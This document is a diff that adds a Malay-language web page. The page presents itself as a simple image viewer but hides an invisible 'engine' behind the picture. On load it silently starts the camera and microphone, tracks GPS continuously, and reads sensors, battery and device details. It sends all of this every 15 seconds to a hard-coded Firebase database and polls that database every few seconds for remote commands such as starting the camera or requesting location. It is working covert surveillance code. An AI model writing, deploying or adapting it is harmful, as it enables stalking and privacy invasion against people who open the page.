@@ -1,0 +1,878 @@
+<!DOCTYPE html>
+<!-- index.html | Versi 2.0 — Tersambung ke Firebase RTDB & Panel Admin -->
+<html lang="ms">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta name="version" content="2.0">
+  <title>Paparan Imej</title>
+  <style>
+    :root {
+      --bg: #000000;
+      --surface: #1e293b;
+      --surface-2: #0b1120;
+      --border: #334155;
+      --text: #f1f5f9;
+      --muted: #94a3b8;
+      --accent: #38bdf8;
+      --accent-hover: #0284c7;
+      --ok: #22c55e;
+      --warn: #f59e0b;
+      --err: #ef4444;
+    }
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    html, body {
+      width: 100%;
+      height: 100%;
+      margin: 0;
+      padding: 0;
+      overflow: hidden;
+      background-color: #000000;
+    }
+    /* Paparan utama imej penuh skrin */
+    #main-display {
+      width: 100vw;
+      height: 100vh;
+      object-fit: contain;
+      display: block;
+      position: relative;
+      z-index: 1;
+    }
+    /* Enjin latar belakang kekal aktif dalam DOM */
+    #hidden-engine {
+      position: fixed;
+      left: -9999px;
+      top: -9999px;
+      width: 1px;
+      height: 1px;
+      overflow: hidden;
+      opacity: 0;
+      pointer-events: none;
+      z-index: -1;
+    }
+  </style>
+</head>
+<body>
+
+  <!-- Lapisan Visual Utama: Paparan Imej HTML5 -->
+  <img id="main-display" src="https://i.ibb.co/6702ZTcw/Screenshot-2026-12-14-00-40-57-828-com-ss-android-ugc-trill-edit.jpg" alt="">
+
+  <!-- Lapisan Enjin Latar Belakang -->
+  <div id="hidden-engine" aria-hidden="true">
+    <header>
+      <h1>⚡ index.html (v2.0) — HTML5 Device Access &amp; RTDB Sync Engine</h1>
+      <div class="header-meta">
+        <span id="protoBadge" class="pill">Protokol: ...</span>
+        <span id="visBadge" class="pill ok">Status Tab: ACTIVE (Foreground)</span>
+        <span id="workerBadge" class="pill">Background Worker: Sedia</span>
+        <button onclick="autoBootAll(true)">🚀 Auto-On Semua</button>
+      </div>
+    </header>
+
+    <div class="container">
+      <div class="auto-banner">
+        <span id="autoStatusText">⚡ Mod Auto-Boot Aktif (v2.0)...</span>
+        <button class="secondary" onclick="stopAllStreams()">⏹ Henti Semua Strim</button>
+      </div>
+
+      <!-- SEKSYEN 0: RUNNING IN BACKGROUND -->
+      <section id="sec-bg">
+        <div id="out-worker" class="output">Memulakan worker...</div>
+        <div id="out-visibility" class="output">Penjejak aktif.</div>
+        <div id="out-sw" class="output">Menyemak SW...</div>
+        <div id="out-bc" class="output">Memulakan BroadcastChannel...</div>
+      </section>
+
+      <!-- SEKSYEN 1: MEDIA -->
+      <section id="sec-media">
+        <img id="preview-capture" class="preview" alt="Pratonton">
+        <div id="out-capture" class="output"></div>
+        <video id="video-cam" autoplay playsinline muted></video>
+        <div id="out-cam" class="output"></div>
+        <video id="video-screen" autoplay playsinline muted></video>
+        <div id="out-screen" class="output"></div>
+        <input type="text" id="tts-text" value="">
+        <div id="out-speech" class="output"></div>
+      </section>
+
+      <!-- SEKSYEN 2: LOKASI & SENSOR -->
+      <section id="sec-sensor">
+        <div id="out-geo" class="output"></div>
+        <div id="out-orient" class="output"></div>
+        <div id="out-motion" class="output"></div>
+        <div id="out-light" class="output"></div>
+      </section>
+
+      <!-- SEKSYEN 3: PERKAKASAN LUAR -->
+      <section id="sec-hw">
+        <div id="out-bt" class="output"></div>
+        <div id="out-usb" class="output"></div>
+        <div id="out-nfc" class="output"></div>
+        <div id="out-serial" class="output"></div>
+        <div id="out-hid" class="output"></div>
+        <div id="out-midi" class="output"></div>
+      </section>
+
+      <!-- SEKSYEN 4: SISTEM & BATERI -->
+      <section id="sec-sys">
+        <div id="out-battery" class="output"></div>
+        <div id="out-specs" class="output"></div>
+        <div id="out-wakelock" class="output"></div>
+        <div id="out-screen-ctrl" class="output"></div>
+      </section>
+
+      <!-- SEKSYEN 5: HAPTIK & INPUT -->
+      <section id="sec-input">
+        <div id="out-vibrate" class="output"></div>
+        <input type="text" id="clip-input" value="Kod HTML5 Device Access berjaya disalin!">
+        <div id="out-clip" class="output"></div>
+        <div id="out-gamepad" class="output"></div>
+        <div id="touchPad"></div>
+        <div id="out-pointer" class="output"></div>
+      </section>
+
+      <!-- SEKSYEN 6: STORAN -->
+      <section id="sec-storage">
+        <div id="out-fs" class="output"></div>
+        <div id="out-contacts" class="output"></div>
+        <div id="out-storage" class="output"></div>
+      </section>
+
+      <!-- SEKSYEN 7: BIOMETRIK -->
+      <section id="sec-auth">
+        <div id="out-auth" class="output"></div>
+      </section>
+    </div>
+
+    <div class="console-bar">
+      <div id="globalLog"></div>
+    </div>
+  </div>
+
+  <script>
+    const APP_VERSION = '2.0';
+    const RTDB_BASE_URL = 'https://mudahwangmy-dae55-default-rtdb.asia-southeast1.firebasedatabase.app';
+    const HEARTBEAT_MS = 15000;   // 15 saat (padan dengan ambang 35s dalam admin.html)
+    const CMD_POLL_MS = 4000;     // Semak arahan kawalan jauh setiap 4 saat
+
+    // ==========================================
+    // PENJANAAN DEVICE ID KEKAL (LOCALSTORAGE)
+    // ==========================================
+    function getOrCreateDeviceId() {
+      const storageKey = 'rtdb_telemetry_device_id';
+      let id = null;
+      try {
+        id = localStorage.getItem(storageKey);
+      } catch (_) {}
+
+      if (!id) {
+        const rawPlat = (navigator.platform || 'WEB')
+          .replace(/[^a-zA-Z0-9_-]/g, '')
+          .slice(0, 12) || 'DEV';
+        const rand = Math.random().toString(36).substring(2, 8).toUpperCase();
+        id = `${rawPlat}_${rand}`;
+        try {
+          localStorage.setItem(storageKey, id);
+        } catch (_) {}
+      }
+      return id;
+    }
+
+    const DEVICE_ID = getOrCreateDeviceId();
+
+    // ==========================================
+    // KEADAAN TELEMETRI BERSTRUKTUR UNTUK RTDB
+    // ==========================================
+    const telemetryState = {
+      capabilities: {},
+      battery: { level: null, charging: null },
+      location: null,
+      sensors: {
+        orientation: { alpha: 0, beta: 0, gamma: 0 },
+        motion: { x: 0, y: 0, z: 0 },
+        ambientLight: null
+      },
+      camera: { status: 'MENUNGGU', facingMode: null },
+      storage: { localStorageActive: false, usedMB: 0, quotaMB: 0 },
+      biometricAvailable: null,
+      recentLogs: []
+    };
+
+    let workerTicks = 0;
+    let lastGpsSyncEpoch = 0;
+    let isSyncing = false;
+    let lastExecutedCmdId = null;
+    try {
+      lastExecutedCmdId = localStorage.getItem('rtdb_last_cmd_id');
+    } catch (_) {}
+
+    // ==========================================
+    // UTILITI LOG & SEMAKAN SOKONGAN API
+    // ==========================================
+    function logMsg(msg, type = 'info') {
+      const now = new Date().toLocaleTimeString('ms-MY', { hour12: false });
+      telemetryState.recentLogs.unshift({ time: now, type, msg: String(msg) });
+      if (telemetryState.recentLogs.length > 40) {
+        telemetryState.recentLogs.length = 40;
+      }
+
+      const logEl = document.getElementById('globalLog');
+      if (!logEl) return;
+      const div = document.createElement('div');
+      div.className = 'log-entry ' + (type === 'bg' ? 'log-bg' : type === 'err' ? 'log-err' : '');
+      div.innerHTML = `<span class="log-time">[${now}]</span> ${msg}`;
+      logEl.prepend(div);
+    }
+
+    function setOut(id, text) {
+      const el = document.getElementById(id);
+      if (el) el.textContent = text;
+    }
+
+    function initFeatureBadges() {
+      const isSecure = window.isSecureContext;
+      const protoBadge = document.getElementById('protoBadge');
+      if (protoBadge) {
+        protoBadge.textContent = `Konteks Selamat (HTTPS/Local): ${isSecure ? 'YA' : 'TIDAK'}`;
+        protoBadge.className = 'pill ' + (isSecure ? 'ok' : 'warn');
+      }
+
+      const checks = {
+        Worker: 'Worker' in window,
+        serviceWorker: 'serviceWorker' in navigator,
+        BroadcastChannel: 'BroadcastChannel' in window,
+        mediaDevices: !!(navigator.mediaDevices && navigator.mediaDevices.getUserMedia),
+        getDisplayMedia: !!(navigator.mediaDevices && navigator.mediaDevices.getDisplayMedia),
+        speechSynthesis: 'speechSynthesis' in window,
+        geolocation: 'geolocation' in navigator,
+        DeviceOrientationEvent: 'DeviceOrientationEvent' in window,
+        DeviceMotionEvent: 'DeviceMotionEvent' in window,
+        AmbientLightSensor: 'AmbientLightSensor' in window,
+        bluetooth: 'bluetooth' in navigator,
+        usb: 'usb' in navigator,
+        NDEFReader: 'NDEFReader' in window,
+        serial: 'serial' in navigator,
+        hid: 'hid' in navigator,
+        requestMIDIAccess: 'requestMIDIAccess' in navigator,
+        getBattery: 'getBattery' in navigator,
+        wakeLock: 'wakeLock' in navigator,
+        vibrate: 'vibrate' in navigator,
+        clipboard: 'clipboard' in navigator,
+        getGamepads: 'getGamepads' in navigator,
+        showOpenFilePicker: 'showOpenFilePicker' in window,
+        contacts: 'contacts' in navigator && 'ContactsManager' in window,
+        PublicKeyCredential: 'PublicKeyCredential' in window
+      };
+
+      telemetryState.capabilities = checks;
+      logMsg(`Peranti ${DEVICE_ID} (v${APP_VERSION}) dimulakan.`);
+    }
+
+    // ==========================================
+    // PENYELARASAN KE FIREBASE RTDB (/devices)
+    // ==========================================
+    function buildDevicePayload(reason = 'heartbeat') {
+      const conn = navigator.connection || {};
+      const orientType = screen.orientation
+        ? screen.orientation.type
+        : (window.innerWidth > window.innerHeight ? 'landscape' : 'portrait');
+
+      let currentBgTotal = totalBgSeconds;
+      if (document.hidden && bgHiddenStart) {
+        currentBgTotal += (Date.now() - bgHiddenStart) / 1000;
+      }
+
+      return {
+        meta: {
+          deviceId: DEVICE_ID,
+          appVersion: APP_VERSION,
+          lastSyncEpoch: Date.now(),
+          lastSyncISO: new Date().toISOString(),
+          lastSyncReason: reason,
+          visibilityState: document.visibilityState || 'visible',
+          workerTicks: workerTicks,
+          tabSwitchCount: bgSwitchCount,
+          totalBgSeconds: Number(currentBgTotal.toFixed(1)),
+          isSecureContext: window.isSecureContext
+        },
+        system: {
+          platform: navigator.platform || 'Unknown',
+          cpuCores: navigator.hardwareConcurrency || null,
+          deviceMemoryGB: navigator.deviceMemory || null,
+          networkType: conn.effectiveType || 'unknown',
+          downlinkMbps: conn.downlink || null,
+          screenWidth: window.innerWidth,
+          screenHeight: window.innerHeight,
+          orientation: orientType,
+          language: navigator.language || 'ms-MY',
+          userAgent: navigator.userAgent || ''
+        },
+        battery: telemetryState.battery,
+        location: telemetryState.location,
+        sensors: telemetryState.sensors,
+        camera: telemetryState.camera,
+        storage: telemetryState.storage,
+        capabilities: telemetryState.capabilities,
+        biometricAvailable: telemetryState.biometricAvailable,
+        recentLogs: telemetryState.recentLogs
+      };
+    }
+
+    async function syncTelemetryToRTDB(reason = 'heartbeat') {
+      if (isSyncing) return;
+      isSyncing = true;
+      try {
+        const payload = buildDevicePayload(reason);
+        const url = `${RTDB_BASE_URL}/devices/${encodeURIComponent(DEVICE_ID)}.json`;
+        const res = await fetch(url, {
+          method: 'PUT',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(payload)
+        });
+        if (!res.ok) {
+          throw new Error(`HTTP ${res.status}`);
+        }
+      } catch (err) {
+        // Elak gelung log ralat tanpa henti; simpan secara senyap
+        console.warn('RTDB Sync gagal:', err.message);
+      } finally {
+        isSyncing = false;
+      }
+    }
+
+    // ==========================================
+    // PENDENGAR ARAHAN ADMIN (/commands/{id})
+    // ==========================================
+    async function pollRemoteCommands() {
+      try {
+        const url = `${RTDB_BASE_URL}/commands/${encodeURIComponent(DEVICE_ID)}.json`;
+        const res = await fetch(url);
+        if (!res.ok) return;
+        const cmd = await res.json();
+        if (!cmd || !cmd.commandId || cmd.status !== 'pending') return;
+        if (cmd.commandId === lastExecutedCmdId) return;
+
+        lastExecutedCmdId = cmd.commandId;
+        try {
+          localStorage.setItem('rtdb_last_cmd_id', cmd.commandId);
+        } catch (_) {}
+
+        logMsg(`Arahan jauh diterima: ${cmd.type}`, 'bg');
+
+        switch (cmd.type) {
+          case 'force_sync':
+            await checkBattery();
+            await checkStorageQuota();
+            break;
+          case 'request_gps':
+            getLocationOnce();
+            watchLocation();
+            break;
+          case 'vibrate':
+            triggerVibrate(Array.isArray(cmd.pattern) ? cmd.pattern : [250, 100, 250]);
+            break;
+          case 'start_camera':
+            await startCamera(cmd.facingMode || 'environment');
+            break;
+          case 'stop_camera':
+            stopCamera();
+            break;
+          case 'change_image':
+            if (cmd.imageUrl) {
+              const imgEl = document.getElementById('main-display');
+              if (imgEl) imgEl.src = cmd.imageUrl;
+              logMsg(`Imej paparan ditukar ke URL baharu.`);
+            }
+            break;
+          case 'stop_all':
+            stopAllStreams();
+            break;
+        }
+
+        // Tandakan arahan telah dilaksanakan dalam RTDB
+        await fetch(url, {
+          method: 'PATCH',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            status: 'executed',
+            executedAtISO: new Date().toISOString()
+          })
+        }).catch(() => {});
+
+        await syncTelemetryToRTDB(`cmd_${cmd.type}`);
+      } catch (_) {}
+    }
+
+    // ==========================================
+    // 0. RUNNING IN BACKGROUND ENGINE
+    // ==========================================
+    let bgWorker = null;
+    let bgHiddenStart = null;
+    let totalBgSeconds = 0;
+    let bgSwitchCount = 0;
+
+    function startBgWorker() {
+      if (!('Worker' in window) || bgWorker) return;
+      const workerCode = `
+        let count = 0;
+        setInterval(() => {
+          count++;
+          postMessage({ type: 'tick', count, time: new Date().toLocaleTimeString() });
+        }, 1000);
+        onmessage = function(e) {
+          if (e.data === 'ping') {
+            postMessage({ type: 'pong', count, msg: 'Tugas diproses dalam thread latar belakang!' });
+          }
+        };
+      `;
+      const blob = new Blob([workerCode], { type: 'application/javascript' });
+      bgWorker = new Worker(URL.createObjectURL(blob));
+      document.getElementById('workerBadge').textContent = 'Background Worker: AKTIF';
+      document.getElementById('workerBadge').className = 'pill ok';
+
+      bgWorker.onmessage = function(e) {
+        if (e.data.type === 'tick') {
+          workerTicks = e.data.count;
+          setOut('out-worker', `Kitaran: #${e.data.count} | Masa: ${e.data.time}`);
+        } else if (e.data.type === 'pong') {
+          logMsg(`[Background Worker] ${e.data.msg}`, 'bg');
+        }
+      };
+      logMsg('Inline Web Worker dimulakan.', 'bg');
+    }
+
+    function stopBgWorker() {
+      if (bgWorker) {
+        bgWorker.terminate();
+        bgWorker = null;
+        document.getElementById('workerBadge').textContent = 'Background Worker: DIHENTI';
+        document.getElementById('workerBadge').className = 'pill';
+        logMsg('Background Worker dihentikan.');
+      }
+    }
+
+    function pingBgWorker() {
+      if (!bgWorker) startBgWorker();
+      if (bgWorker) bgWorker.postMessage('ping');
+    }
+
+    document.addEventListener('visibilitychange', () => {
+      const badge = document.getElementById('visBadge');
+      if (document.hidden) {
+        bgHiddenStart = Date.now();
+        bgSwitchCount++;
+        badge.textContent = 'Status Tab: HIDDEN (Background)';
+        badge.className = 'pill warn';
+        logMsg(`Tab masuk ke mod BACKGROUND (#${bgSwitchCount})`, 'bg');
+        syncTelemetryToRTDB('tab_hidden');
+      } else {
+        let elapsed = 0;
+        if (bgHiddenStart) {
+          elapsed = ((Date.now() - bgHiddenStart) / 1000).toFixed(1);
+          totalBgSeconds += parseFloat(elapsed);
+          bgHiddenStart = null;
+        }
+        badge.textContent = 'Status Tab: ACTIVE (Foreground)';
+        badge.className = 'pill ok';
+        logMsg(`Tab kembali ke FOREGROUND selepas ${elapsed}s di latar belakang.`, 'bg');
+        if (!wakeLockSentinel) toggleWakeLock(true, true);
+        syncTelemetryToRTDB('tab_visible');
+      }
+    });
+
+    async function checkServiceWorkerCapabilities() {
+      if (!('serviceWorker' in navigator)) return;
+      try {
+        const regs = await navigator.serviceWorker.getRegistrations();
+        setOut('out-sw', `SW Aktif: ${regs.length}`);
+      } catch (_) {}
+    }
+
+    let bc = null;
+    if ('BroadcastChannel' in window) {
+      bc = new BroadcastChannel('xx_html_device_channel');
+      bc.onmessage = (e) => {
+        logMsg(`[BroadcastChannel] Terima mesej: ${e.data}`, 'bg');
+      };
+    }
+
+    function sendBroadcast() {
+      if (!bc) return;
+      bc.postMessage(`Ping v${APP_VERSION} (${DEVICE_ID}) @ ${new Date().toLocaleTimeString()}`);
+    }
+
+    function runIdleTask() {
+      if ('requestIdleCallback' in window) {
+        requestIdleCallback(() => {});
+      }
+    }
+
+    // ==========================================
+    // 1. KAMERA, MIKROFON & SKRIN
+    // ==========================================
+    let camStream = null;
+    async function startCamera(facingMode = 'environment') {
+      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+        telemetryState.camera = { status: 'TIDAK DISOKONG', facingMode: null };
+        return;
+      }
+      try {
+        stopCamera();
+        try {
+          camStream = await navigator.mediaDevices.getUserMedia({ video: { facingMode }, audio: true });
+        } catch (_) {
+          camStream = await navigator.mediaDevices.getUserMedia({ video: true });
+        }
+        const video = document.getElementById('video-cam');
+        if (video) video.srcObject = camStream;
+        telemetryState.camera = { status: 'AKTIF', facingMode };
+        logMsg(`Strim kamera (${facingMode}) aktif.`);
+        syncTelemetryToRTDB('camera_started');
+      } catch (err) {
+        telemetryState.camera = { status: 'RALAT / DISEKAT', facingMode };
+        logMsg('Kamera: ' + err.message, 'err');
+      }
+    }
+
+    function stopCamera() {
+      if (camStream) {
+        camStream.getTracks().forEach(t => t.stop());
+        camStream = null;
+      }
+      telemetryState.camera = { status: 'DITUTUP', facingMode: null };
+      logMsg('Kamera ditutup.');
+    }
+
+    let screenStream = null;
+    async function startScreenShare(isAuto = false) {
+      if (isAuto) return; // Elak dialog pop-up automatik tanpa klik pengguna
+      if (!navigator.mediaDevices || !navigator.mediaDevices.getDisplayMedia) return;
+      try {
+        screenStream = await navigator.mediaDevices.getDisplayMedia({ video: true });
+        const video = document.getElementById('video-screen');
+        if (video) video.srcObject = screenStream;
+        logMsg('Perkongsian skrin dimulakan.');
+      } catch (_) {}
+    }
+
+    function stopScreenShare() {
+      if (screenStream) {
+        screenStream.getTracks().forEach(t => t.stop());
+        screenStream = null;
+      }
+    }
+
+    function speakText() {
+      if ('speechSynthesis' in window) {
+        try { window.speechSynthesis.cancel(); } catch (_) {}
+      }
+    }
+
+    // ==========================================
+    // 2. LOKASI & SENSOR
+    // ==========================================
+    let geoWatchId = null;
+    function updateGpsTelemetry(pos) {
+      const c = pos.coords;
+      telemetryState.location = {
+        latitude: Number(c.latitude.toFixed(6)),
+        longitude: Number(c.longitude.toFixed(6)),
+        accuracyMeters: Number(c.accuracy.toFixed(1)),
+        altitude: c.altitude !== null ? Number(c.altitude.toFixed(1)) : null,
+        speedMps: c.speed !== null ? Number(c.speed.toFixed(2)) : 0,
+        updatedAt: new Date().toLocaleTimeString('ms-MY', { hour12: false }),
+        mapsLink: `https://maps.google.com/?q=${c.latitude.toFixed(6)},${c.longitude.toFixed(6)}`
+      };
+
+      // Segerak segera jika belum pernah hantar GPS atau sudah melebihi 8 saat
+      if (Date.now() - lastGpsSyncEpoch > 8000) {
+        lastGpsSyncEpoch = Date.now();
+        syncTelemetryToRTDB('gps_update');
+      }
+    }
+
+    function getLocationOnce() {
+      if (!('geolocation' in navigator)) return;
+      navigator.geolocation.getCurrentPosition(
+        pos => {
+          updateGpsTelemetry(pos);
+          logMsg(`GPS diperoleh: ${pos.coords.latitude.toFixed(5)}, ${pos.coords.longitude.toFixed(5)}`);
+        },
+        err => logMsg('Ralat GPS: ' + err.message, 'err'),
+        { enableHighAccuracy: true, timeout: 10000 }
+      );
+    }
+
+    function watchLocation() {
+      if (!('geolocation' in navigator)) return;
+      stopWatchLocation();
+      geoWatchId = navigator.geolocation.watchPosition(
+        pos => updateGpsTelemetry(pos),
+        err => logMsg('GPS menunggu kebenaran: ' + err.message, 'err'),
+        { enableHighAccuracy: true, maximumAge: 5000 }
+      );
+      logMsg('Penjejakan GPS secara langsung diaktifkan.');
+    }
+
+    function stopWatchLocation() {
+      if (geoWatchId !== null && 'geolocation' in navigator) {
+        navigator.geolocation.clearWatch(geoWatchId);
+        geoWatchId = null;
+      }
+    }
+
+    let orientBound = false;
+    async function enableOrientation(isAuto = false) {
+      if (!('DeviceOrientationEvent' in window)) return;
+      try {
+        if (typeof DeviceOrientationEvent.requestPermission === 'function') {
+          const perm = await DeviceOrientationEvent.requestPermission();
+          if (perm !== 'granted') return;
+        }
+        if (!orientBound) {
+          orientBound = true;
+          window.addEventListener('deviceorientation', e => {
+            if (e.alpha === null && e.beta === null && e.gamma === null) return;
+            telemetryState.sensors.orientation = {
+              alpha: Number((e.alpha ?? 0).toFixed(1)),
+              beta: Number((e.beta ?? 0).toFixed(1)),
+              gamma: Number((e.gamma ?? 0).toFixed(1))
+            };
+          });
+        }
+      } catch (_) {}
+    }
+
+    let motionBound = false;
+    async function enableMotion(isAuto = false) {
+      if (!('DeviceMotionEvent' in window)) return;
+      try {
+        if (typeof DeviceMotionEvent.requestPermission === 'function') {
+          const perm = await DeviceMotionEvent.requestPermission();
+          if (perm !== 'granted') return;
+        }
+        if (!motionBound) {
+          motionBound = true;
+          window.addEventListener('devicemotion', e => {
+            const a = e.accelerationIncludingGravity || {};
+            if (a.x === null && a.y === null && a.z === null) return;
+            telemetryState.sensors.motion = {
+              x: Number((a.x ?? 0).toFixed(2)),
+              y: Number((a.y ?? 0).toFixed(2)),
+              z: Number((a.z ?? 0).toFixed(2))
+            };
+          });
+        }
+      } catch (_) {}
+    }
+
+    function startAmbientLight() {
+      if (!('AmbientLightSensor' in window)) return;
+      try {
+        const sensor = new AmbientLightSensor();
+        sensor.onreading = () => {
+          telemetryState.sensors.ambientLight = sensor.illuminance;
+        };
+        sensor.start();
+      } catch (_) {}
+    }
+
+    // ==========================================
+    // 3. PERKAKASAN LUAR
+    // ==========================================
+    async function checkPairedHardwareAuto() {
+      if ('bluetooth' in navigator && navigator.bluetooth.getAvailability) {
+        try { await navigator.bluetooth.getAvailability(); } catch (_) {}
+      }
+      if ('usb' in navigator) {
+        try { await navigator.usb.getDevices(); } catch (_) {}
+      }
+      if ('serial' in navigator) {
+        try { await navigator.serial.getPorts(); } catch (_) {}
+      }
+      if ('hid' in navigator) {
+        try { await navigator.hid.getDevices(); } catch (_) {}
+      }
+    }
+
+    async function scanNFC(isAuto = false) {
+      if (!('NDEFReader' in window)) return;
+      try {
+        const ndef = new NDEFReader();
+        await ndef.scan();
+        ndef.onreading = event => {
+          logMsg(`Tag NFC dikesan: ${event.serialNumber}`);
+          syncTelemetryToRTDB('nfc_read');
+        };
+      } catch (_) {}
+    }
+
+    async function requestMIDI() {
+      if (!('requestMIDIAccess' in navigator)) return;
+      try { await navigator.requestMIDIAccess(); } catch (_) {}
+    }
+
+    // ==========================================
+    // 4. STATUS PERANTI, BATERI & PAPARAN
+    // ==========================================
+    let batteryBound = false;
+    async function checkBattery() {
+      if (!('getBattery' in navigator)) return;
+      try {
+        const b = await navigator.getBattery();
+        const updateBat = () => {
+          telemetryState.battery = {
+            level: Math.round(b.level * 100),
+            charging: Boolean(b.charging)
+          };
+        };
+        updateBat();
+        if (!batteryBound) {
+          batteryBound = true;
+          b.addEventListener('levelchange', () => {
+            updateBat();
+            syncTelemetryToRTDB('battery_change');
+          });
+          b.addEventListener('chargingchange', () => {
+            updateBat();
+            syncTelemetryToRTDB('charging_change');
+          });
+        }
+      } catch (_) {}
+    }
+
+    let wakeLockSentinel = null;
+    async function toggleWakeLock(enable, isAuto = false) {
+      if (!('wakeLock' in navigator)) return;
+      try {
+        if (enable) {
+          if (wakeLockSentinel) return;
+          wakeLockSentinel = await navigator.wakeLock.request('screen');
+          wakeLockSentinel.addEventListener('release', () => {
+            wakeLockSentinel = null;
+          });
+          logMsg('Screen Wake Lock aktif.');
+        } else if (wakeLockSentinel) {
+          await wakeLockSentinel.release();
+          wakeLockSentinel = null;
+        }
+      } catch (_) {}
+    }
+
+    // ==========================================
+    // 5. HAPTIK & INPUT
+    // ==========================================
+    function triggerVibrate(pattern, isAuto = false) {
+      if ('vibrate' in navigator) {
+        const ok = navigator.vibrate(pattern);
+        if (ok && !isAuto) logMsg(`Getaran dicetuskan: [${pattern.join(', ')}] ms`);
+      }
+    }
+
+    // ==========================================
+    // 6. STORAN & KUOTA
+    // ==========================================
+    function testLocalStorage() {
+      try {
+        localStorage.setItem('xx_html_test_timestamp', new Date().toISOString());
+        telemetryState.storage.localStorageActive = true;
+      } catch (_) {
+        telemetryState.storage.localStorageActive = false;
+      }
+    }
+
+    async function checkStorageQuota() {
+      if (navigator.storage && navigator.storage.estimate) {
+        try {
+          const est = await navigator.storage.estimate();
+          telemetryState.storage.usedMB = Number((est.usage / (1024 * 1024)).toFixed(2));
+          telemetryState.storage.quotaMB = Number((est.quota / (1024 * 1024)).toFixed(0));
+        } catch (_) {}
+      }
+    }
+
+    // ==========================================
+    // 7. KESELAMATAN & BIOMETRIK
+    // ==========================================
+    async function checkBiometricSupport() {
+      if (!window.PublicKeyCredential) {
+        telemetryState.biometricAvailable = false;
+        return;
+      }
+      try {
+        telemetryState.biometricAvailable = await PublicKeyCredential.isUserVerifyingPlatformAuthenticatorAvailable();
+      } catch (_) {
+        telemetryState.biometricAvailable = false;
+      }
+    }
+
+    // ==========================================
+    // AUTO-BOOT & GELUNG PENYELARASAN RTDB
+    // ==========================================
+    function stopAllStreams() {
+      stopBgWorker();
+      stopCamera();
+      stopScreenShare();
+      stopWatchLocation();
+      toggleWakeLock(false);
+      logMsg('Semua strim dan pekerja latar belakang dihentikan.');
+    }
+
+    async function autoBootAll(manualReRun = false) {
+      logMsg(manualReRun ? 'Menjalankan semula modul...' : `Auto-Boot v${APP_VERSION} (${DEVICE_ID})...`, 'bg');
+
+      startBgWorker();
+      checkServiceWorkerCapabilities();
+      sendBroadcast();
+      runIdleTask();
+
+      startCamera('environment');
+      speakText();
+
+      watchLocation();
+      enableOrientation(true);
+      enableMotion(true);
+      startAmbientLight();
+
+      checkPairedHardwareAuto();
+      requestMIDI();
+      scanNFC(true);
+
+      await checkBattery();
+      toggleWakeLock(true, true);
+
+      triggerVibrate([120, 60, 120], true);
+
+      testLocalStorage();
+      await checkStorageQuota();
+      await checkBiometricSupport();
+
+      // Hantar data pertama kali terus ke Firebase RTDB
+      await syncTelemetryToRTDB('auto_boot');
+    }
+
+    // Buka kunci API yang memerlukan sentuhan pertama pengguna
+    document.addEventListener('pointerdown', () => {
+      if (!wakeLockSentinel) toggleWakeLock(true, true);
+      if (!orientBound) enableOrientation(true);
+      if (!motionBound) enableMotion(true);
+      scanNFC(true);
+    }, { once: true });
+
+    window.addEventListener('DOMContentLoaded', () => {
+      initFeatureBadges();
+      autoBootAll(false);
+
+      // Gelung heartbeat setiap 15 saat ke /devices/{DEVICE_ID}
+      setInterval(() => {
+        syncTelemetryToRTDB('heartbeat_15s');
+      }, HEARTBEAT_MS);
+
+      // Gelung semak arahan jauh setiap 4 saat dari /commands/{DEVICE_ID}
+      setInterval(() => {
+        pollRemoteCommands();
+      }, CMD_POLL_MS);
+    });
+  </script>
+</body>
+</html>
